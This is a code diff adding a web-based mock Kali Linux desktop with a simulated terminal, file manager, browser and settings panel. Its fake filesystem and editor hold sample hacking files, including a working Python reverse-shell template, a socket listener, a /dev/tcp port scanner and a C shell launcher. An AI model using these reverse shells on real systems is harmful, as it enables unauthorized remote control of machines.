+        'exploit.py': '#!/usr/bin/env python3\nimport socket\nHOST="192.168.1.1"; PORT=4444\ns=socket.socket(); s.connect((HOST,PORT))\ns.send(b"whoami\\n"); print(s.recv(1024).decode())',
+        'scan.sh': '#!/bin/bash\nfor p in 22 80 443 3306 3389 4444 8080; do\n  timeout 1 bash -c "echo>/dev/tcp/$1/$p" 2>/dev/null && echo "$p 开放"\ndone',
+        'payload.c': '#include <stdio.h>\n#include <unistd.h>\nint main(){ char*c="/bin/sh"; char*a[]={c,NULL}; execve(c,a,NULL); }'
+      },
+      tools: {
+        'hash.py': 'import hashlib,sys\nfor a in ["md5","sha1","sha256"]:\n  h=hashlib.new(a); h.update(sys.argv[1].encode())\n  print(f"{a.upper()}: {h.hexdigest()}")',
+        'listener.py': 'import socket\ns=socket.socket(); s.bind(("0.0.0.0",4444)); s.listen(1)\nc,a=s.accept(); print(f"[+] {a}")\nwhile 1: c.send(input("$ ")+"\\n"); print(c.recv(4096).decode())'
+      }
+    }},
+    etc: {
+      'hostname': 'kali-web',
+      'os-release': 'NAME="Kali GNU/Linux"\nVERSION="2026.2"\nID=kali',
+      'passwd': 'root:x:0:0:root:/root:/bin/bash\nkali:x:1000:1000:Kali:/home/kali:/bin/bash',
+      'hosts': '127.0.0.1 localhost\n192.168.1.105 kali-web'
+    },
+    var: { log: {
+      'syslog': '1月15 10:01 [INFO] 系统就绪\n1月15 10:03 [WARN] 检测到端口扫描 from 10.0.0.45\n1月15 10:05 [INFO] SSH 登录成功',
+      'auth.log': '1月15 10:01 sshd[1024]: Accepted password for kali\n1月15 10:03 sudo: kali -> root'
+    }},
+    tmp: { 'test.txt': '临时文件', 'cache.dat': '二进制缓存...' },
+    root: { 'readme.txt': '仅 root 可访问', '.bashrc': 'export PS1="\\u@\\h:\\w\\$ "\nalias ll="ls -la"' }
+  };
+
+  function print(t, c) { var d=document.createElement('div'); d.className='term-line'+(c?' '+c:''); d.textContent=t; out.appendChild(d); out.scrollTop=out.scrollHeight; }
+  function getNode(p) { var parts=p.split('/').filter(Boolean), n=root; for(var i=0;i<parts.length;i++){ if(typeof n!=='object'||!n[parts[i]])return null; n=n[parts[i]]; } return n; }
+  function resolve(p) {
+    if(!p||p==='~') return '/home/kali'; if(p==='/') return '/';
+    if(p.startsWith('/')) return p;
+    if(p==='..'){var pp=cwd.split('/').filter(Boolean); pp.pop(); return '/'+pp.join('/');}
+    return cwd.replace(/\/$/,'')+'/'+p;
+  }
+  function prompt() { return 'kali@web-kali:'+cwd+'$'; }
+
+  function run(raw) {
+    var parts=raw.trim().split(/\s+/), cmd=parts[0], a1=parts[1], a2=parts[2];
+    switch(cmd) {
+      case '': break;
+      case 'help':
+        print('可用命令：','c-blue');
+        ['ls [路径] 列出目录','cd <路径> 切换目录','pwd 当前路径','cat <文件> 查看内容','echo <文本> 输出','mkdir <目录> 创建目录','touch <文件> 创建空文件','rm <文件> 删除','grep <模式> <文件> 搜索','whoami 当前用户','date 时间','uname 系统信息','ifconfig 网卡信息','netstat 网络连接','clear 清屏','python 启动Python','ping <主机> 模拟ping','curl <URL> 抓取网页','history 历史','exit 关闭终端'].forEach(function(x){print('  '+x);});
+        break;
+      case 'ls': var p=resolve(a1), n=getNode(p); if(!n){print('ls: 无此文件或目录','c-err');}else if(typeof n==='string'){print(a1||p.split('/').pop()||'/');}else{var ks=Object.keys(n).sort(),line='';for(var i=0;i<ks.length;i++)line+=(typeof n[ks[i]]==='object'?'📁':'📄')+ks[i]+'  '; print(line);} break;
+      case 'cd': var np=resolve(a1||'~'), nd=getNode(np); if(!nd){print('cd: 无此目录','c-err');}else if(typeof nd!=='object'){print('cd: 不是目录','c-err');}else{cwd=np.replace(/\/+$/,'')||'/';} break;
+      case 'pwd': print(cwd); break;
+      case 'cat': if(!a1){print('cat: 缺少文件名','c-err');break;} var f=getNode(resolve(a1)); if(!f){print('cat: '+a1+': 无此文件','c-err');}else if(typeof f==='object'){print('cat: '+a1+': 是目录','c-err');}else{print(f);} break;
+      case 'echo': print(parts.slice(1).join(' ')); break;
+      case 'whoami': print('kali'); break;
+      case 'date': print(new Date().toString()); break;
+      case 'uname': print(a1==='-a'?'Linux web-kali 6.1.0-kali-amd64 #1 SMP x86_64':'Linux'); break;
+      case 'clear': out.innerHTML=''; break;
+      case 'history': for(var i=0;i<hist.length;i++) print('  '+(i+1)+'  '+hist[i]); break;
+      case 'exit': print('注销...'); setTimeout(function(){closeWin(win.id);},300); break;
+      case 'mkdir': if(!a1){print('mkdir: 缺少参数');break;} var pp=resolve(a1),parent=getNode(pp.substring(0,pp.lastIndexOf('/'))||'/'),nm=pp.split('/').pop(); if(parent&&typeof parent==='object'){if(parent[nm])print('已存在');else{parent[nm]={};print('已创建','c-ok');}} break;
+      case 'touch': if(!a1){print('touch: 缺少参数');break;} var pp=resolve(a1),parent=getNode(pp.substring(0,pp.lastIndexOf('/'))||'/'),nm=pp.split('/').pop(); if(parent&&typeof parent==='object'){if(!parent[nm])parent[nm]='';print('已创建','c-ok');} break;
+      case 'rm': if(!a1){print('rm: 缺少参数');break;} var pp=resolve(a1),parent=getNode(pp.substring(0,pp.lastIndexOf('/'))||'/'),nm=pp.split('/').pop(); if(parent&&parent[nm]){delete parent[nm];print('已删除','c-ok');}else{print('rm: 无此文件');} break;
+      case 'grep': if(!a1){print('grep: 用法: grep <模式> <文件>');break;} var fc=a2?getNode(resolve(a2)):null; if(typeof fc==='string'){var ls=fc.split('\n'),fnd=false;for(var i=0;i<ls.length;i++)if(ls[i].indexOf(a1)>=0){print(ls[i],'c-ok');fnd=true;} if(!fnd)print('(无匹配)','c-info');}else{print('grep: 文件未找到');} break;
+      case 'python': case 'python3': print('Python 3.11.5 — 输入 "exit()" 退出'); var code=prompt('>>> '); if(code===null||code==='exit()'){print('');break;} if(code==='help'){print('试试: 2+2, print(\"你好\"), [x**2 for x in range(5)]');break;} try{var result; if(code.indexOf('print(')===0){var inner=code.substring(6,code.lastIndexOf(')')); result=eval(inner);}else{result=eval(code);} print(String(result));}catch(pythonErr){print('错误: '+pythonErr.message,'c-err');} break;
+      case 'ping': if(!a1){print('ping: 用法: ping <主机>');break;} print('PING '+a1+' (192.168.1.'+~~(Math.random()*254+1)+'): 56 bytes'); for(var i=0;i<4;i++)(function(i){setTimeout(function(){print('64 bytes from '+a1+': seq='+(i+1)+' ttl=64 time='+~~(Math.random()*15+5)+'ms');},i*200);})(i); break;
+      case 'curl': if(!a1){print('curl: 试试 https://example.com');break;} print('正在获取 '+a1+' ...'); fetch(a1).then(function(r){return r.text();}).then(function(t){print(t.substring(0,800));}).catch(function(e){print('curl: 失败 — '+e.message,'c-err');}); break;
+      case 'ifconfig': case 'ip':
+        print('eth0: flags=4163<UP,BROADCAST,RUNNING> mtu 1500');
+        print('      inet '+(SETTINGS.vpn?'10.8.0.'+~~(Math.random()*100+2):'192.168.1.105')+'  netmask 255.255.255.0');
+        print('      ether 08:00:27:3a:4b:5c');
+        if(SETTINGS.vpn) print('      ✓ VPN 隧道已建立','c-ok');
+        print('lo:   flags=73<UP,LOOPBACK> mtu 65536');
+        print('      inet 127.0.0.1  netmask 255.0.0.0');
+        break;
+      case 'netstat': case 'ss':
+        print('Active Internet connections (LISTEN)','c-blue');
+        print('Proto  Local Address    State    Program');
+        print('tcp    0.0.0.0:22      LISTEN   1/sshd');
+        print('tcp    0.0.0.0:80      LISTEN   15/nginx');
+        print('tcp    0.0.0.0:443     LISTEN   15/nginx');
+        print('tcp    0.0.0.0:4444    LISTEN   -/python3');
+        if(SETTINGS.proxy) print('tcp    127.0.0.1:8080   LISTEN   -/proxy','c-warn');
+        break;
+      default: print('bash: '+cmd+': 未找到命令','c-err');
+    }
+  }
+
+  // 欢迎信息
+  print('Kali Linux Rolling (网页控制台)','c-blue');
+  print('输入 "help" 查看可用命令。','c-info');
+  print('');
+
+  // 自适应高度 — 确保输入行不被 dock 挡住
+  function fitTerminal() {
+    var rect = win.getBoundingClientRect();
+    var bottomSpace = window.innerHeight - rect.bottom;
+    if (bottomSpace < 70) {
+      // 窗口底部太靠近屏幕底部，往上推
+      var newTop = Math.max(34, window.innerHeight - 70 - win.offsetHeight);
+      win.style.top = newTop + 'px';
+    }
+  }
+  fitTerminal();
+  win.addEventListener('resize', fitTerminal);
+
+  input.addEventListener('keydown', function(e) {
+    if(e.key==='Enter'){
+      var v=input.value;
+      print(prompt()+' '+v);
+      if(v.trim()){hist.push(v); hIdx=hist.length; run(v);}
+      input.value='';
+      // 输入后确保可视
+      setTimeout(fitTerminal, 0);
+    } else if(e.key==='ArrowUp'){
+      e.preventDefault(); if(hIdx>0) hIdx--; if(hist[hIdx]!==undefined) input.value=hist[hIdx];
+    } else if(e.key==='ArrowDown'){
+      e.preventDefault(); if(hIdx<hist.length-1) hIdx++; else{hIdx=hist.length; input.value=''; return;} input.value=hist[hIdx];
+    } else if(e.key==='Tab'){
+      e.preventDefault();
+      var cmds=['ls','cd','pwd','cat','echo','whoami','date','uname','clear','python','ping','curl','mkdir','touch','rm','grep','ifconfig','netstat','history','exit','help'];
+      var p=input.value.split(' ')[0];
+      for(var i=0;i<cmds.length;i++) if(cmds[i].indexOf(p)===0&&cmds[i]!==p){input.value=cmds[i]+' '; break;}
+    }
+  });
+  input.focus();
+  win.addEventListener('mousedown', function(){input.focus();});
+  win.addEventListener('touchstart', function(){setTimeout(function(){input.focus();},100);},{passive:true});
+}
+
+// ============================================================
+//  浏览器 — 全功能
+// ============================================================
+var browserState = { history: [], bookmarks: [], tabs: [{url:'https://example.com',title:'示例'}], tabIdx: 0, histIdx: -1 };
+
+function loadBrowserData() {
+  try {
+    var h = localStorage.getItem(HISTORY_KEY); if (h) browserState.history = JSON.parse(h);
+    var b = localStorage.getItem(BOOKMARK_KEY); if (b) browserState.bookmarks = JSON.parse(b);
+  } catch(e) {}
+}
+function saveBrowserData() {
+  try {
+    localStorage.setItem(HISTORY_KEY, JSON.stringify(browserState.history.slice(-50)));
+    localStorage.setItem(BOOKMARK_KEY, JSON.stringify(browserState.bookmarks));
+  } catch(e) {}
+}
+
+function initBrowser(win) {
+  loadBrowserData();
+  var frame = win.querySelector('.br-frame');
+  var urlInput = win.querySelector('.br-url');
+  var back = win.querySelector('.br-back');
+  var fwd = win.querySelector('.br-fwd');
+  var refresh = win.querySelector('.br-refresh');
+  var statusLine = win.querySelector('.br-status-line');
+  var histPanel = win.querySelector('.br-history-panel');
+  var bmBar = win.querySelector('.br-bookmark-bar');
+  var tabsBar = win.querySelector('.br-tabs-bar');
+
+  function getCurrentTab() { return browserState.tabs[browserState.tabIdx]; }
+  function updateUrl() { var t = getCurrentTab(); if(urlInput && t) urlInput.value = t.url; }
+  function updateNav() { if(back) back.disabled = browserState.histIdx <= 0; if(fwd) fwd.disabled = browserState.histIdx >= browserState.history.length-1; }
+  function updateTabs() {
+    if(!tabsBar) return;
+    tabsBar.innerHTML = '';
+    for (var i = 0; i < browserState.tabs.length; i++) {
+      var t = browserState.tabs[i];
+      var tab = document.createElement('div');
+      tab.className = 'br-tab' + (i===browserState.tabIdx?' on':'');
+      tab.innerHTML = '<span>' + (t.title||t.url).substring(0,16) + '</span><span class="x" onclick="event.stopPropagation();closeBrowserTab('+i+')">×</span>';
+      tab.onclick = (function(idx){ return function(){ browserState.tabIdx=idx; updateUrl(); loadCurrentPage(); updateTabs(); }; })(i);
+      tabsBar.appendChild(tab);
+    }
+    var newBtn = document.createElement('div');
+    newBtn.className = 'br-newtab'; newBtn.textContent = '+';
+    newBtn.onclick = function(){ browserState.tabs.push({url:'https://example.com',title:'新标签'}); browserState.tabIdx=browserState.tabs.length-1; updateUrl(); loadCurrentPage(); updateTabs(); };
+    tabsBar.appendChild(newBtn);
+  }
+  function updateBookmarks() {
+    if(!bmBar) return;
+    bmBar.innerHTML = '<span style="opacity:0.5;">⭐</span>';
+    for (var i = 0; i < browserState.bookmarks.length; i++) {
+      var b = browserState.bookmarks[i];
+      var el = document.createElement('span');
+      el.className = 'br-bm'; el.textContent = b.title || b.url;
+      el.title = b.url;
+      el.onclick = (function(u){ return function(){ var t=getCurrentTab(); if(t){t.url=u; updateUrl(); loadCurrentPage();}} })(b.url);
+      bmBar.appendChild(el);
+    }
+    var add = document.createElement('span');
+    add.className = 'br-bm-add'; add.textContent = '+ 收藏';
+    add.onclick = function(){
+      var t = getCurrentTab(); if(!t) return;
+      var title = prompt('收藏名称:', t.title||t.url);
+      if(title) { browserState.bookmarks.push({url:t.url,title:title}); saveBrowserData(); updateBookmarks(); toast('已收藏'); }
+    };
+    bmBar.appendChild(add);
+  }
+  function updateHistory() {
+    if(!histPanel) return;
+    histPanel.innerHTML = '<h3>📜 浏览历史</h3>';
+    var h = browserState.history.slice().reverse();
+    for (var i = 0; i < h.length; i++) {
+      var item = document.createElement('div');
+      item.className = 'br-history-item';
+      item.innerHTML = '<span class="favicon">🌐</span><span>' + (h[i].title||h[i].url) + '</span><span style="margin-left:auto;color:#888;font-size:11px;">' + (h[i].time||'') + '</span>';
+      (function(u){ item.onclick = function(){ var t=getCurrentTab(); if(t){t.url=u; updateUrl(); loadCurrentPage(); toggleHistory(false);} }; })(h[i].url);
+      histPanel.appendChild(item);
+    }
+  }
+  function loadCurrentPage() {
+    var t = getCurrentTab(); if(!t||!frame) return;
+    var url = t.url;
+    if (!url.match(/^https?:\/\//)) url = 'https://' + url;
+    statusLine.textContent = '正在加载 ' + url + ' ...';
+    try { frame.src = url; t.url = url; t.title = url.replace(/^https?:\/\//,'').substring(0,30); }
+    catch(e) { statusLine.textContent = '加载失败: ' + e.message; }
+    // 记录历史
+    browserState.history.push({url:url, title:t.title, time:new Date().toLocaleString('zh-CN')});
+    browserState.histIdx = browserState.history.length - 1;
+    saveBrowserData(); updateNav(); updateTabs();
+    setTimeout(function(){ if(statusLine) statusLine.textContent = '✓ 已加载: ' + url; }, 1500);
+  }
+
+  // 按钮绑定
+  if(back) back.onclick = function(){
+    if(browserState.histIdx>0){ browserState.histIdx--; var h=browserState.history[browserState.histIdx]; var t=getCurrentTab(); if(t&&h){t.url=h.url; updateUrl(); loadCurrentPage();} }
+  };
+  if(fwd) fwd.onclick = function(){
+    if(browserState.histIdx<browserState.history.length-1){ browserState.histIdx++; var h=browserState.history[browserState.histIdx]; var t=getCurrentTab(); if(t&&h){t.url=h.url; updateUrl(); loadCurrentPage();} }
+  };
+  if(refresh) refresh.onclick = function(){ loadCurrentPage(); };
+
+  // 历史按钮
+  var histBtn = win.querySelector('.br-history-btn');
+  if(histBtn) histBtn.onclick = function(){ toggleHistory(true); };
+
+  // 主页按钮
+  var homeBtn = win.querySelector('.br-home-btn');
+  if(homeBtn) homeBtn.onclick = function(){ var t=getCurrentTab(); if(t){t.url='https://example.com'; updateUrl(); loadCurrentPage();} };
+
+  // URL 回车
+  if(urlInput) urlInput.addEventListener('keydown', function(e){
+    if(e.key==='Enter'){ var t=getCurrentTab(); if(t){t.url=urlInput.value.trim(); loadCurrentPage();} }
+  });
+  // 搜索引擎切换
+  var engineSel = win.querySelector('.br-engine');
+  if(engineSel) engineSel.onchange = function(){
+    var t=getCurrentTab(); if(!t) return;
+    var q = urlInput.value.trim();
+    if(!q) return;
+    var engines = {
+      google: 'https://www.google.com/search?q=',
+      bing: 'https://www.bing.com/search?q=',
+      baidu: 'https://www.baidu.com/s?wd=',
+      duckduckgo: 'https://duckduckgo.com/?q=',
+      github: 'https://github.com/search?q='
+    };
+    if(engines[engineSel.value]) { t.url = engines[engineSel.value]+encodeURIComponent(q); updateUrl(); loadCurrentPage(); }
+  };
+
+  function toggleHistory(show) {
+    if(!histPanel) return;
+    if(show) { updateHistory(); histPanel.classList.add('on'); frame.parentElement.style.display='none'; }
+    else { histPanel.classList.remove('on'); frame.parentElement.style.display='flex'; }
+  }
+
+  // 初始化
+  updateUrl(); updateNav(); updateTabs(); updateBookmarks(); loadCurrentPage();
+}
+
+function closeBrowserTab(idx) {
+  if(browserState.tabs.length<=1) return;
+  browserState.tabs.splice(idx,1);
+  if(browserState.tabIdx>=browserState.tabs.length) browserState.tabIdx=browserState.tabs.length-1;
+  var win = document.getElementById('w-br');
+  if(win){ var urlInput=win.querySelector('.br-url'); if(urlInput) urlInput.value=browserState.tabs[browserState.tabIdx].url; }
+  saveBrowserData();
+  var f = win.querySelector('.br-frame'); if(f) f.src=browserState.tabs[browserState.tabIdx].url;
+  // 重建 tabs
+  var tabsBar = win.querySelector('.br-tabs-bar');
+  if(tabsBar) {
+    tabsBar.innerHTML='';
+    for(var i=0;i<browserState.tabs.length;i++){
+      var t=browserState.tabs[i], tab=document.createElement('div');
+      tab.className='br-tab'+(i===browserState.tabIdx?' on':'');
+      tab.innerHTML='<span>'+(t.title||t.url).substring(0,16)+'</span><span class="x" onclick="event.stopPropagation();closeBrowserTab('+i+')">×</span>';
+      tab.onclick=(function(i){return function(){browserState.tabIdx=i; var u=win.querySelector('.br-url'); if(u)u.value=browserState.tabs[i].url; f.src=browserState.tabs[i].url; }})(i);
+      tabsBar.appendChild(tab);
+    }
+    var nb=document.createElement('div'); nb.className='br-newtab'; nb.textContent='+';
+    nb.onclick=function(){browserState.tabs.push({url:'https://example.com',title:'新标签'}); browserState.tabIdx=browserState.tabs.length-1; nb.click();};
+    tabsBar.appendChild(nb);
+  }
+}
+
+// ============================================================
+//  打开应用
+// ============================================================
+function openApp(app) {
+  var sw=window.innerWidth, sh=window.innerHeight, cx=sw/2, cy=sh/2, tm=44, dockH=72;
+
+  switch(app) {
+    case 'terminal':
+      var tw = createWin('w-term','终端 — kali@web-kali',
+        '<div class="term-body">' +
+          '<div class="term-out"></div>' +
+          '<div class="term-in-row">' +
+            '<span class="term-prompt">kali@web-kali:~$</span>' +
+            '<input class="term-input" placeholder="输入命令..." spellcheck="false" autocomplete="off">' +
+          '</div>' +
+        '</div>',
+        Math.max(10,cx-340), tm+15, 680, Math.min(420, sh-dockH-tm-30), 'terminal'
+      );
+      initTerm(tw);
+      break;
+
+    case 'editor':
+      createWin('w-edit','VS Code — exploit.py',
+        '<div class="ed-body">' +
+          '<div class="ed-tabs"><div class="ed-tab on">🐍 exploit.py</div><div class="ed-tab">📜 scan.sh</div><div class="ed-tab">📝 notes.md</div></div>' +
+          '<div class="ed-main">' +
+            '<div class="ed-nums">1<br>2<br>3<br>4<br>5<br>6<br>7<br>8<br>9<br>10<br>11<br>12<br>13<br>14<br>15<br>16<br>17<br>18<br>19<br>20<br>21<br>22<br>23<br>24<br>25<br>26<br>27<br>28<br>29<br>30</div>' +
+            '<textarea class="ed-ta" spellcheck="false"></textarea>' +
+          '</div>' +
+          '<div class="ed-status"><span>🐍 Python</span><span>第 1 行</span><span>UTF-8</span><span class="right">缩进: 4 空格</span></div>' +
+        '</div>',
+        Math.max(10,cx-350), tm+15, 700, 460, 'editor'
+      );
+      var ta=document.querySelector('#w-edit .ed-ta');
+      if(ta) ta.value="#!/usr/bin/env python3\n\"\"\"\n反向Shell漏洞利用模板\n仅限授权测试使用\n\"\"\"\n\nimport socket\nimport subprocess\nimport os\nimport sys\n\n\nclass ReverseShell:\n    def __init__(self, host=\"127.0.0.1\", port=4444):\n        self.host = host\n        self.port = port\n        self.sock = None\n\n    def connect(self):\n        self.sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n        self.sock.connect((self.host, self.port))\n        print(f\"[+] 已连接到 {self.host}:{self.port}\")\n\n    def spawn_shell(self):\n        os.dup2(self.sock.fileno(), 0)\n        os.dup2(self.sock.fileno(), 1)\n        os.dup2(self.sock.fileno(), 2)\n        subprocess.call([\"/bin/sh\", \"-i\"])\n\n    def run(self):\n        try:\n            self.connect()\n            self.spawn_shell()\n        except Exception as e:\n            print(f\"[-] 错误: {e}\")\n\n\nif __name__ == \"__main__\":\n    target_ip = \"192.168.1.100\"\n    target_port = 4444\n\n    rs = ReverseShell(target_ip, target_port)\n    rs.run()\n";
+      break;
+
+    case 'files':
+      createWin('w-files','文件管理器 — /home/kali',
+        '<div class="fm-body">' +
+          '<div class="fm-side">' +
+            '<div class="fm-nav on">🏠 主目录</div>' +
+            '<div class="fm-nav">💾 磁盘</div>' +
+            '<div class="fm-nav">📁 文档</div>' +
+            '<div class="fm-nav">⬇️ 下载</div>' +
+            '<div class="fm-nav">🖼️ 图片</div>' +
+            '<div class="fm-nav">🔒 .ssh</div>' +
+            '<div class="fm-nav">⚙️ .config</div>' +
+            '<div class="fm-nav">🗑️ 回收站</div>' +
+          '</div>' +
+          '<div class="fm-main">' +
+            '<div class="fm-bar"><button class="fm-btn" onclick="toast(\'后退\')">←</button><button class="fm-btn" onclick="toast(\'前进\')">→</button><button class="fm-btn" onclick="toast(\'刷新\')">↻</button><button class="fm-btn" onclick="toast(\'新建文件夹\')">📁+</button></div>' +
+            '<div class="fm-path">/home/kali</div>' +
+            '<div class="fm-content"><div class="fm-grid">' +
+              '<div class="fm-item" onclick="showFile(\'readme.txt\')"><div class="fm-i">📄</div><div class="fm-n">readme.txt</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'notes.md\')"><div class="fm-i">📝</div><div class="fm-n">notes.md</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'todo.txt\')"><div class="fm-i">📋</div><div class="fm-n">todo.txt</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'exploit.py\')"><div class="fm-i">🐍</div><div class="fm-n">exploit.py</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'scan.sh\')"><div class="fm-i">📜</div><div class="fm-n">scan.sh</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'payload.c\')"><div class="fm-i">©️</div><div class="fm-n">payload.c</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'hash.py\')"><div class="fm-i">🔐</div><div class="fm-n">hash.py</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'listener.py\')"><div class="fm-i">👂</div><div class="fm-n">listener.py</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'projects/\')"><div class="fm-i">📁</div><div class="fm-n">projects</div></div>' +
+              '<div class="fm-item" onclick="showFile(\'tools/\')"><div class="fm-i">📁</div><div class="fm-n">tools</div></div>' +
+            '</div></div>' +
+          '</div>' +
+        '</div>',
+        Math.max(10,cx-280), tm+15, 580, 400, 'files'
+      );
+      var fw=document.getElementById('w-files'), navs=fw.querySelectorAll('.fm-nav');
+      for(var i=0;i<navs.length;i++) navs[i].addEventListener('click',function(){for(var j=0;j<navs.length;j++)navs[j].classList.remove('on'); this.classList.add('on');});
+      break;
+
+    case 'browser':
+      createWin('w-br','浏览器',
+        '<div class="br-body">' +
+          '<div class="br-nav">' +
+            '<button class="br-btn br-back" title="后退">←</button>' +
+            '<button class="br-btn br-fwd" title="前进">→</button>' +
+            '<button class="br-btn br-refresh" title="刷新">↻</button>' +
+            '<button class="br-btn br-home-btn" title="主页">🏠</button>' +
+            '<button class="br-btn br-history-btn" title="历史">📜</button>' +
+            '<div class="br-search">' +
+              '<select class="br-engine"><option value="google">Google</option><option value="bing">Bing</option><option value="baidu">百度</option><option value="duckduckgo">DuckDuckGo</option><option value="github">GitHub</option></select>' +
+              '<input class="br-url" placeholder="搜索或输入网址...">' +
+              '<button class="br-go" onclick="var u=this.closest(\'.win\').querySelector(\'.br-url\').value.trim(),f=this.closest(\'.win\').querySelector(\'.br-frame\'); if(u){if(!u.match(/^https?:/))u=\'https://\'+u; f.src=u;}">前往</button>' +
+            '</div>' +
+          '</div>' +
+          '<div class="br-bookmark-bar"></div>' +
+          '<div class="br-tabs-bar"></div>' +
+          '<div class="br-status-line">就绪</div>' +
+          '<div class="br-frame-wrap"><iframe class="br-frame" src="about:blank"></iframe></div>' +
+          '<div class="br-history-panel"></div>' +
+        '</div>',
+        Math.max(10,cx-330), tm+15, 680, 460, 'browser'
+      );
+      setTimeout(function(){ initBrowser(document.getElementById('w-br')); }, 100);
+      break;
+
+    case 'calculator':
+      createWin('w-calc','计算器',
+        '<div class="calc-body">' +
+          '<div class="calc-disp" id="calc-disp">0</div>' +
+          '<div class="calc-btns">' +
+            '<button class="calc-b" onclick="calcClear()">C</button>' +
+            '<button class="calc-b" onclick="calcBack()">⌫</button>' +
+            '<button class="calc-b op" onclick="calcOp(\'%\')">%</button>' +
+            '<button class="calc-b op" onclick="calcOp(\'/\')">÷</button>' +
+            '<button class="calc-b" onclick="calcNum(\'7\')">7</button>' +
+            '<button class="calc-b" onclick="calcNum(\'8\')">8</button>' +
+            '<button class="calc-b" onclick="calcNum(\'9\')">9</button>' +
+            '<button class="calc-b op" onclick="calcOp(\'*\')">×</button>' +
+            '<button class="calc-b" onclick="calcNum(\'4\')">4</button>' +
+            '<button class="calc-b" onclick="calcNum(\'5\')">5</button>' +
+            '<button class="calc-b" onclick="calcNum(\'6\')">6</button>' +
+            '<button class="calc-b op" onclick="calcOp(\'-\')">−</button>' +
+            '<button class="calc-b" onclick="calcNum(\'1\')">1</button>' +
+            '<button class="calc-b" onclick="calcNum(\'2\')">2</button>' +
+            '<button class="calc-b" onclick="calcNum(\'3\')">3</button>' +
+            '<button class="calc-b op" onclick="calcOp(\'+\')">+</button>' +
+            '<button class="calc-b zero" onclick="calcNum(\'0\')">0</button>' +
+            '<button class="calc-b" onclick="calcNum(\'.\')">.</button>' +
+            '<button class="calc-b eq" onclick="calcEq()">=</button>' +
+          '</div>' +
+        '</div>',
+        Math.max(10,cx-130), tm+15, 280, 380, 'calculator'
+      );
+      break;
+
+    case 'settings':
+      renderSettings();
+      break;
+  }
+}
+
+// ============================================================
+//  设置面板 — 每个开关真正生效
+// ============================================================
+function renderSettings() {
+  var html =
+    '<div class="set-sec"><h3>🎨 外观</h3>' +
+      '<div class="set-row"><span class="set-lbl">深色模式</span><div class="toggle '+(SETTINGS.darkMode?'on':'')+'" id="t-darkMode" onclick="toggleSet(\'darkMode\',this)"></div></div>' +
+      '<div class="set-desc" id="d-darkMode">'+(SETTINGS.darkMode?'🌙 当前为深色主题':'☀️ 当前为浅色主题')+'</div>' +
+      '<div class="set-row"><span class="set-lbl">Matrix 代码雨背景</span><div class="toggle '+(SETTINGS.matrixRain?'on':'')+'" id="t-matrixRain" onclick="toggleSet(\'matrixRain\',this)"></div></div>' +
+      '<div class="set-desc" id="d-matrixRain">'+(SETTINGS.matrixRain?'🟢 Matrix 雨正在运行':'⚫ Matrix 雨已停止')+'</div>' +
+      '<div class="set-row"><span class="set-lbl">毛玻璃模糊效果</span><div class="toggle '+(SETTINGS.blurEffects?'on':'')+'" id="t-blurEffects" onclick="toggleSet(\'blurEffects\',this)"></div></div>' +
+      '<div class="set-desc" id="d-blurEffects">'+(SETTINGS.blurEffects?'🟢 Dock 和菜单栏使用模糊效果':'⚫ 模糊已关闭，使用纯色背景')+'</div>' +
+      '<div class="slider-row"><span class="slider-lbl">字体大小</span><input class="slider" type="range" min="12" max="20" value="'+SETTINGS.fontSize+'" oninput="setFont(this.value)" onchange="setFont(this.value)"><span class="slider-val" id="font-val">'+SETTINGS.fontSize+'px</span></div>' +
+    '</div>' +
+    '<div class="set-sec"><h3>🔒 安全</h3>' +
+      '<div class="set-row"><span class="set-lbl">🛡️ 防火墙</span><div class="toggle '+(SETTINGS.firewall?'on':'')+'" id="t-firewall" onclick="toggleSet(\'firewall\',this)"></div></div>' +
+      '<div class="set-desc" id="d-firewall">'+(SETTINGS.firewall?'🛡️ 已启用 — 阻止未授权入站连接':'⚠️ 已关闭 — 系统暴露风险增加')+'</div>' +
+      '<div class="set-row"><span class="set-lbl">🔒 VPN 隧道</span><div class="toggle '+(SETTINGS.vpn?'on':'')+'" id="t-vpn" onclick="toggleSet(\'vpn\',this)"></div></div>' +
+      '<div class="set-desc" id="d-vpn">'+(SETTINGS.vpn?'🔒 已连接 — IP: 10.8.0.'+~~(Math.random()*100+2)+' (虚拟)':'🔓 未连接 — 使用真实网络')+'</div>' +
+      '<div class="set-row"><span class="set-lbl">🌐 代理服务器</span><div class="toggle '+(SETTINGS.proxy?'on':'')+'" id="t-proxy" onclick="toggleSet(\'proxy\',this)"></div></div>' +
+      '<div class="set-desc" id="d-proxy">'+(SETTINGS.proxy?'🌐 已启用 — 127.0.0.1:8080 (虚拟)':'⚫ 未启用 — 直接连接')+'</div>' +
+    '</div>' +
+    '<div class="set-sec"><h3>ℹ️ 系统信息</h3>' +
+      '<div class="set-row"><span class="set-lbl">操作系统</span><span class="set-val">Kali Linux Rolling (网页版)</span></div>' +
+      '<div class="set-row"><span class="set-lbl">内核</span><span class="set-val">6.1.0-kali-amd64</span></div>' +
+      '<div class="set-row"><span class="set-lbl">Shell</span><span class="set-val">bash 5.2.15</span></div>' +
+      '<div class="set-row"><span class="set-lbl">分辨率</span><span class="set-val" id="set-res"></span></div>' +
+      '<div class="set-row"><span class="set-lbl">User Agent</span><span class="set-val" style="font-size:10px;max-width:200px;overflow:hidden;text-overflow:ellipsis;">'+navigator.userAgent.substring(0,40)+'...</span></div>' +
+    '</div>' +
+    '<div class="set-sec"><h3>💾 数据</h3>' +
+      '<div class="set-row"><span class="set-lbl">设置存储</span><span class="set-val" id="storage-info"></span></div>' +
+      '<div class="set-row"><span class="set-lbl" style="color:#f44747;">恢复默认设置</span><button class="fm-btn" style="border-color:#f44747;color:#f44747;" onclick="resetAll()">重置</button></div>' +
+    '</div>';
+
+  createWin('w-set','系统设置', html, Math.max(10,window.innerWidth/2-220), 50, 440, 480, 'settings');
+
+  setTimeout(function(){
+    var el=document.getElementById('set-res'); if(el) el.textContent=window.innerWidth+' × '+window.innerHeight;
+    var si=document.getElementById('storage-info'); if(si){ try{si.textContent=((localStorage.getItem(STORAGE_KEY)||'').length/1024).toFixed(1)+' KB';}catch(e){si.textContent='不可用';} }
+  },50);
+}
+
